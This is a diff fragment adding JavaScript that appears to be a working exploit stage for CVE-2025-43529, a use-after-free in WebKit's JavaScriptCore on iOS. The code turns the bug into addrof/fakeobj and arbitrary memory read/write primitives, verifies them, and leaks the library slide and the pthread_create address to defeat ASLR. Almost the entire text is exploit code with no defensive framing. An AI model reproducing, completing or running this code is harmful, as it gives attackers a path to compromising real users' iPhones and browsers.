+      if (!got0 || got0 === MAGIC) {
+        log(opts, 'got skip next got0=' + hex(got0 || 0n));
+        return;
+      }
+      p.got_rw = false;
+      p.got_20700 = false;
+      log(opts, 'gotwr skip live-slot q=' + hex(got0) + ' no marker plant');
+    };
+    try { readU64({}, 0n); readU32({}, 0n); } catch (eW0) {
+  // [BRIDGE] intentionally swallowed
+}
+    try {
+      st.gotStage({
+        jsc_slide: 1n,
+        read64: function () { return 0x180000000n; },
+        read32: function () { return 0n; }
+      }, 1n, { log: function () {} });
+    } catch (eWarm) {
+  // [BRIDGE] intentionally swallowed
+}
+    scribblePre = st;
+    log(opts, 'scribble prealloc ok');
+    return scribblePre;
+  }
+
+  // Zero-allocation overlay. Any log/BigInt/new after UAF GCs the pair on iOS 26.
+  function overlayScribbleNoAlloc() {
+    var st = scribblePre;
+    if (!st || !st.boxed || !st.unboxed) return false;
+    var boxed = st.boxed;
+    var unboxed = st.unboxed;
+    var holder = st.holder;
+    var se = st.scribbleElement;
+    var results = st.results;
+    var junk0 = st.junk0;
+    holder.p1 = st.darkSwordHeaderDouble;
+
+    boxed[0] = holder;
+    f64[0] = unboxed[0];
+    addOffToConv(0x10);
+    unboxed[0] = f64[0];
+    var changeScribble = boxed[0];
+    st.changeScribble = changeScribble;
+
+    results[0] = changeScribble[0];
+    results[1] = junk0[0];
+    f64[0] = results[0];
+    if (u32[1] >= 0x10000) u32[1] = (u32[1] - 0x10000) >>> 0;
+    holder.p1 = f64[0];
+
+    se.p3 = 1.1;
+    se[0] = 1.1;
+    f64[0] = changeScribble[0];
+    if (u32[1] >= 0x10000) u32[1] = (u32[1] - 0x10000) >>> 0;
+    holder.p1 = f64[0];
+    st.originalCell = changeScribble[0];
+
+    boxed[0] = st.read64BigUint64;
+    f64[0] = unboxed[0];
+    addOffToConv(8);
+    changeScribble[1] = f64[0];
+    f64[0] = se[1];
+    st.vecLo = u32[0];
+    st.vecHi = u32[1];
+    addOffToConv(0x10);
+    st.read64BigUint64[0] = 0x10000000006n;
+    st.read64U32[2] = u32[0];
+    st.read64U32[3] = u32[1];
+    boxed[0] = st.read64Str;
+    f64[0] = unboxed[0];
+    addOffToConv(8);
+    changeScribble[1] = f64[0];
+    u32[0] = st.vecLo;
+    u32[1] = st.vecHi;
+    se[0] = f64[0];
+    return true;
+  }
+
+  function buildScribbleRW(p, addrof, fakeobj, opts) {
+    opts = opts || {};
+    var st = scribblePre;
+    if (!st || !st.changeScribble) {
+      if (st) {
+        st.addrof = addrof;
+        st.fakeobj = fakeobj;
+        st.boxed = p.boxed_arr;
+        st.unboxed = p.unboxed_arr;
+        if (!overlayScribbleNoAlloc()) return false;
+      } else {
+        return false;
+      }
+    }
+    p.addrofUAF = addrof;
+    p.fakeobjUAF = fakeobj;
+    p._scribbleElement = st.scribbleElement;
+    p._changeScribble = st.changeScribble;
+    p.read64 = st.read64;
+    p.read32 = st.read32;
+    p.write64 = st.write64;
+    p.writeRaw64 = st.writeRaw64;
+    p.write8 = st.write8;
+    p.write16 = st.write16;
+    p.reestablishRead64 = st.reestablishRead64;
+    p.rwRebuildOk = false;
+    var rawAddrof = addrof;
+    p.addrof = function (obj) { return toU64(rawAddrof(obj)); };
+    p.addrofUAF = p.addrof;
+    if (fakeobj) p.fakeobj = fakeobj;
+    return true;
+  }
+
+
+  function sanityCheckRW(p, opts) {
+    opts = opts || {};
+    var addrof = p.addrof;
+    var fakeobj = p.fakeobj;
+    var read64 = p.read64;
+    var write64 = p.write64;
+    if (typeof addrof !== 'function' || typeof fakeobj !== 'function' ||
+        typeof read64 !== 'function' || typeof write64 !== 'function') {
+      return { ok: false, reason: 'primitive_incomplete' };
+    }
+    var st = scribblePre;
+    var probe = (st && st.holder) ? st.holder : null;
+    if (probe) {
+      var a = addrof(probe);
+      if (!plausiblePointer(a)) return { ok: false, reason: 'addrof_implausible:' + hex(a) };
+      if (fakeobj(a) !== probe) return { ok: false, reason: 'fakeobj_addrof_mismatch' };
+    }
+
+    var t = (st && st.sanityArr) ? st.sanityArr : null;
+    if (!t) return { ok: false, reason: 'sanity_arr_missing' };
+    var viewOffs = [0x10n, 0x18n, 0x20n];
+    var td = 0n;
+    var used = 0n;
+    var magic = 0x4142434445464748n;
+    t[0] = magic;
+    for (var i = 0; i < viewOffs.length; i++) {
+      var cand = read64(addrof(t) + viewOffs[i]);
+      if (!plausiblePointer(cand)) continue;
+      if (read64(cand) === magic) {
+        td = cand;
+        used = viewOffs[i];
+        break;
+      }
+    }
+    if (!td) return { ok: false, reason: 'typedarray_vector_not_found' };
+    var magic2 = 0x5152535455565758n;
+    write64(td, magic2);
+    if (t[0] !== magic2) return { ok: false, reason: 'write64_roundtrip_fail got=' + hex(t[0]) };
+    t[0] = magic;
+    if (read64(td) !== magic) return { ok: false, reason: 'read64_roundtrip_fail got=' + hex(read64(td)) };
+    p.rw_live = true;
+    p.rw_ok = true;
+    p.gc_disabled = false;
+    try {
+      p.interposingTuples = t;
+      p._tuplesVec = td;
+      p._tuplesCaptured = 1;
+      var t2 = st && st.sanityArr2;
+      if (t2) {
+        var js2 = addrof(t2);
+        var v2 = read64(js2 + used);
+        p.prev_metadata = t2;
+        p.prev_metadata_data_ptr = v2;
+        p._metaPtr = v2;
+        log(opts, '20700 capture tuples data=' + hex(td) + ' prev=' + hex(v2));
+      } else {
+        log(opts, '20700 capture tuples data=' + hex(td));
+      }
+    } catch (eCap) {
+      log(opts, '20700 capture ' + eCap);
+    }
+    try {
+      var bmp = (typeof self !== 'undefined') ? self.__plantBmp : null;
+      if (bmp) {
+        var js = toU64(addrof(bmp)) & 0x7fffffffffn;
+        p._plantJs = js;
+        var q0 = 0n, q8 = 0n, q10 = 0n, q18 = 0n, q20 = 0n, q28 = 0n, q30 = 0n, q38 = 0n, buf = 0n;
+        try { q0 = toU64(read64(js)); } catch (e0) { q0 = 0n; }
+        try { q8 = toU64(read64(js + 8n)); } catch (e1) { q8 = 0n; }
+        try { q10 = toU64(read64(js + 0x10n)); } catch (e2) { q10 = 0n; }
+        try { q18 = toU64(read64(js + 0x18n)); } catch (e18) { q18 = 0n; }
+        try { q20 = toU64(read64(js + 0x20n)); } catch (e20) { q20 = 0n; }
+        try { q28 = toU64(read64(js + 0x28n)); } catch (e28) { q28 = 0n; }
+        try { q30 = toU64(read64(js + 0x30n)); } catch (e30) { q30 = 0n; }
+        try { q38 = toU64(read64(js + 0x38n)); } catch (e38) { q38 = 0n; }
+        p._plantQ0 = q0;
+        p._plantQ8 = q8;
+        p._plantQ10 = q10;
+        p._plantQ18 = q18;
+        p._plantQ20 = q20;
+        var w = q10 & 0x7fffffffffn;
+        if (w > 0x100000000n && w < 0x400000000n && (w & 7n) === 0n) {
+          try { buf = toU64(read64(w + 0x10n)) & 0x7fffffffffn; } catch (e3) { buf = 0n; }
+        }
+        if (!buf || buf < 0x100000000n) buf = w;
+        p._plantBuf = buf;
+        log(opts, '20700 plant capture js=' + hex(js) + ' q0=' + hex(q0) + ' q8=' + hex(q8) + ' q10=' + hex(q10) + ' q18=' + hex(q18) + ' q20=' + hex(q20) + ' q28=' + hex(q28) + ' q30=' + hex(q30) + ' q38=' + hex(q38) + ' buf=' + hex(buf));
+        function dumpWrap(tag, ptr) {
+          ptr = ptr & 0x7fffffffffn;
+          if (!plausiblePointer(ptr)) return;
+          var a0 = 0n, a8 = 0n, a10 = 0n, a18 = 0n, a20 = 0n;
+          try { a0 = toU64(read64(ptr)); } catch (eA0) {
+  // [BRIDGE] intentionally swallowed
+}
+          try { a8 = toU64(read64(ptr + 8n)); } catch (eA8) {
+  // [BRIDGE] intentionally swallowed
+}
+          try { a10 = toU64(read64(ptr + 0x10n)); } catch (eA10) {
+  // [BRIDGE] intentionally swallowed
+}
+          try { a18 = toU64(read64(ptr + 0x18n)); } catch (eA18) {
+  // [BRIDGE] intentionally swallowed
+}
+          try { a20 = toU64(read64(ptr + 0x20n)); } catch (eA20) {
+  // [BRIDGE] intentionally swallowed
+}
+          log(opts, '20700 plant wrap ' + tag + ' @' + hex(ptr) + ' +0=' + hex(a0) + ' +8=' + hex(a8) + ' +10=' + hex(a10) + ' +18=' + hex(a18) + ' +20=' + hex(a20));
+        }
+        function isCage(ptr) {
+          ptr = ptr & 0x7fffffffffn;
+          return ((ptr >> 24n) & 0xffn) === 0x11n;
+        }
+        function isJsTagged(ptr) {
+          ptr = toU64(ptr);
+          var hi = ptr >> 48n;
+          return hi !== 0n && hi !== 0xffffn;
+        }
+        function nearJs(ptr) {
+          ptr = ptr & 0x7fffffffffn;
+          if (!ptr || (ptr & 7n) !== 0n) return false;
+          if (isCage(ptr)) return false;
+          return ((ptr ^ js) & 0x7fffffffffn) < 0x8000000n;
+        }
+        dumpWrap('+10', q10);
+        if (isJsTagged(q18)) log(opts, '20700 plant skip +18 tagged ' + hex(q18));
+        else dumpWrap('+18', q18);
+        dumpWrap('+20', q20);
+        if (isJsTagged(q18)) {
+          log(opts, '20700 plant skip +18 follow tagged ' + hex(q18));
+        } else {
+          var w0 = 0n, w10 = 0n;
+          try { w0 = toU64(read64(q18 & 0x7fffffffffn)); } catch (eW0) { w0 = 0n; }
+          try { w10 = toU64(read64((q18 & 0x7fffffffffn) + 0x10n)); } catch (eW10) { w10 = 0n; }
+          if (nearJs(w0)) dumpWrap('+18+0', w0);
+          else log(opts, '20700 plant skip +18+0 ' + hex(w0));
+          if (nearJs(w10)) dumpWrap('+18+10', w10);
+          else log(opts, '20700 plant skip +18+10 gigacage/buf ' + hex(w10));
+        }
+      } else {
+        log(opts, '20700 plant capture skip no bmp');
+      }
+    } catch (ePl) {
+      log(opts, '20700 plant capture ' + ePl);
+    }
+    try {
+      root.__cveP = p;
+      root.__cveScribble = st;
+      if (typeof self !== 'undefined') {
+        self.__cveP = p;
+        self.__cveScribble = st;
+      }
+    } catch (ePin) {
+  // [BRIDGE] intentionally swallowed
+}
+    log(opts, 'RW roundtrip ok');
+    try {
+      var pfJs = toU64(p.addrof(parseFloat));
+      var pfExec = toU64(p.read64(pfJs + 0x18n)) & 0x7fffffffffn;
+      var pfNativeRaw = toU64(p.read64(pfExec + 0x28n));
+      var pfNative = pfNativeRaw & 0x7fffffffffn;
+      p.pf_exec = pfExec;
+      p.jsc_native_signed = pfNativeRaw;
+      p.jsc_native = pfNative;
+      p.jsc_slide = pfNative - 0x198d79ba8n;
+      p.jsc_base = 0x197b44000n + p.jsc_slide;
+      p.pthread_create = 0x1dded9ee8n + p.jsc_slide;
+      parkFakeString(p, td);
+      var thk = 0n;
+      var head = 0n;
+      var pad = 0n;
+      var raw18 = 0n;
+      try {
+        raw18 = toU64(p.read64(pfExec + 0x18n));
+        thk = raw18 & 0x7fffffffffn;
+        try { head = toU64(p.read64(thk)); } catch (eH) { head = 0xdeadn; }
+        try { pad = toU64(p.read64(thk + 0xf0n)); } catch (eP) { pad = 0xdeadn; }
+      } catch (eJit) {
+        head = 0xdeadn;
+        pad = 0xdeadn;
+      }
+      var rd50 = 0n;
+      try { rd50 = toU64(p.read64(thk + 0x50n)); } catch (eRd) { rd50 = 0xdeadn; }
+      parkFakeString(p, td);
+      log(opts, 'pf native=' + hex(pfNative) + ' slide=' + hex(p.jsc_slide) + ' thk=' + hex(thk) + ' head=' + hex(head) + ' pad=' + hex(pad) + ' rd50=' + hex(rd50));
+      parkFakeString(p, td);
+      log(opts, 'post_rawtd skip thk=' + hex(thk || 0n));
+      // Heap+JIT reads already proved RW. Absolute dyld GOT/gapi
+      // (0x1f0ed4740 / 0x1ed2cc010 + slide) SIGBUS-kills WebContent
+      // when unslid misses this SoC. Do not touch cache VAs here.
+      p.got_rw = false;
+      p.got_skip = 'cache-va';
+      log(opts, 'gotpath skip cache-va thk=' + hex(thk || 0n) + ' slide=' + hex(p.jsc_slide || 0n));
+      log(opts, 'gapi skip cache-va');
+      parkFakeString(p, td);
+    } catch (ePf) {
+      log(opts, 'pf leak fail');
+    }
+    return { ok: true, vectorOff: used, backing: td };
+  }
+
+  function disableGC(p, opts) {
+    opts = opts || {};
+    var addrof = p.addrof;
+    var read64 = p.read64;
+    if (!addrof || !read64) {
+      log(opts, 'GC disable skip: no_rw addrof=' + !!addrof + ' r64=' + !!read64);
+      return { ok: false, reason: 'no_rw' };
+    }
+    try {
+      var g = (typeof globalThis !== 'undefined') ? globalThis : self;
+      var ag = toU64(addrof(g)) & 0x7fffffffffn;
+      log(opts, 'GC addrof(globalThis) type=bigint v=' + hex(ag));
+      var dump = '';
+      for (var off = 0; off <= 0x78; off += 8) {
+        var v = toU64(read64(ag + BigInt(off)));
+        dump += '+' + hex(BigInt(off)) + '=' + hex(v) + ' ';
+      }
+      log(opts, 'GC gdump ' + dump);
+      log(opts, 'GC disable skip: no_vm_deref');
+      return { ok: false, reason: 'gc_skipped_no_vm_deref' };
+    } catch (e) {
+      log(opts, 'GC disable exception: ' + e);
+      return { ok: false, reason: String(e) };
+    }
+  }
+
+  function install(p, opts) {
+    opts = opts || {};
+    ensureBigIntHelpers();
+    p = p || {};
+    var pair = trigger(Object.assign({}, opts, { overlayNow: true }));
+    if (!pair || !pair.ok) {
+      return { ok: false, reason: (pair && pair.reason) || 'cve_2025_43529_uaf_failed', p: p };
+    }
+    p.boxed_arr = pair.boxed;
+    p.unboxed_arr = pair.unboxed;
+    p.addrof = pair.addrof;
+    p.fakeobj = pair.fakeobj;
+    p.addrofDouble = pair.addrofDouble;
+    p.fakeobjDouble = pair.fakeobjDouble;
+    var scribbled = false;
+    try {
+      scribbled = buildScribbleRW(p, pair.addrof, pair.fakeobj, opts);
+    } catch (eScr) {
+      log(opts, 'scribble exception: ' + eScr);
+      return { ok: false, reason: 'scribble_exception', p: p, pair: pair };
+    }
+    if (!scribbled) {
+      return { ok: false, reason: 'scribble_rw_failed', p: p, pair: pair };
+    }
+    var chk = { ok: false, reason: 'skipped' };
+    try {
+      chk = sanityCheckRW(p, opts);
+      if (!chk.ok && p.rwRebuildOk && p.addrofUAF) {
+        p.addrof = p.addrofUAF;
+        p.fakeobj = p.fakeobjUAF;
+        chk = sanityCheckRW(p, opts);
+      }
+    } catch (eSan) {
+      chk = { ok: false, reason: 'sanity_exception:' + eSan };
+      log(opts, 'sanity exception: ' + eSan);
+    }
+    if (!chk.ok) {
+      p.rw_live = false;
+      p.gc_disabled = false;
+      log(opts, 'RW sanity fail ' + (chk.reason || 'unknown') + ' stop');
+      return { ok: false, reason: 'rw_sanity_failed:' + (chk.reason || 'unknown'), p: p, pair: pair, check: chk };
+    }
+    var gc = { ok: false, reason: 'gc_skipped_after_roundtrip' };
+    p.rw_live = true;
+    p.rw_ok = true;
+    p.gc_disabled = false;
+    p._pair = pair;
+    try {
+      root.__cveP = p;
+      root.__cveScribble = scribblePre;
+      root.__cvePair = pair;
+      if (typeof self !== 'undefined') {
+        self.__cveP = p;
+        self.__cveScribble = scribblePre;
+        self.__cvePair = pair;
+      }
+    } catch (ePin0) {
+  // [BRIDGE] intentionally swallowed
+}
+    p._keep = [
+      scribblePre,
+      scribblePre && scribblePre.sanityArr,
+      scribblePre && scribblePre.holder,
+      scribblePre && scribblePre.scribbleElement,
+      scribblePre && scribblePre.changeScribble,
+      scribblePre && scribblePre.read64Str,
+      scribblePre && scribblePre.read64BigUint64,
+      scribblePre && scribblePre.results,
+      p.boxed_arr,
+      p.unboxed_arr,
+      pair,
+      pair && pair.boxed,
+      pair && pair.unboxed,
+      rootArray,
+      root.__cve202543529Spray
+    ];
+    try {
+      root.__cveKeep = p._keep;
+      root.__cveP = p;
+      if (typeof self !== 'undefined') {
+        self.__cveKeep = p._keep;
+        self.__cveP = p;
+      }
+    } catch (eKeep) {
+  // [BRIDGE] intentionally swallowed
+}
+    var vo = 0x10n;
+    try { if (chk && chk.vectorOff) vo = chk.vectorOff; } catch (eVo) { vo = 0x10n; }
+    try { p.vectorOff = vo; } catch (eVo2) { p.vectorOff = 0x10n; }
+    try { p._keep.push(chk); } catch (ePinChk) {
+  // [BRIDGE] intentionally swallowed
+}
+    try {
+      log(opts, 'cve-2025-43529 addrof/fakeobj ok try=' + pair.try + ' scribble=1 gc=false skip_vm pinned; CVE-2025-43529 RW live gc=false vector_off=' + String(vo));
+    } catch (eAddr) {
+      try { log(opts, 'CVE-2025-43529 RW live gc=false'); } catch (eLive) {
+  // [BRIDGE] intentionally swallowed
+}
+    }
+    try {
+      if (typeof self !== 'undefined' && self.postMessage) self.postMessage({ type: 'rw_live' });
+    } catch (ePm) {
+  // [BRIDGE] intentionally swallowed
+}
+    if (opts.holdAfterRw === false) {
+      return { ok: true, check: chk, gc: gc };
+    }
+    // pin mode: keep UAF objects + leak parseFloat/slide, but never freeze the worker.
+    log(opts, 'install pinning (no freeze)');
+    try {
+      sanityCheckRW(p, Object.assign({}, opts, { holdAfterRw: true }));
+    } catch (ePinHold) {
+      log(opts, 'pin leak fail ' + ePinHold);
+    }
+    return { ok: true, check: chk, gc: gc };
+  }
+
+  var api = {
+    trigger: trigger,
+    buildScribbleRW: buildScribbleRW,
+    sanityCheckRW: sanityCheckRW,
+    disableGC: disableGC,
+    install: install,
+    itof: itof,
+    ftoi: ftoi,
+    hex: hex
+  };
+  root.__cve202543529 = api;
+  if (typeof module !== 'undefined') module.exports = api;
+})(typeof globalThis !== 'undefined' ? globalThis : self);
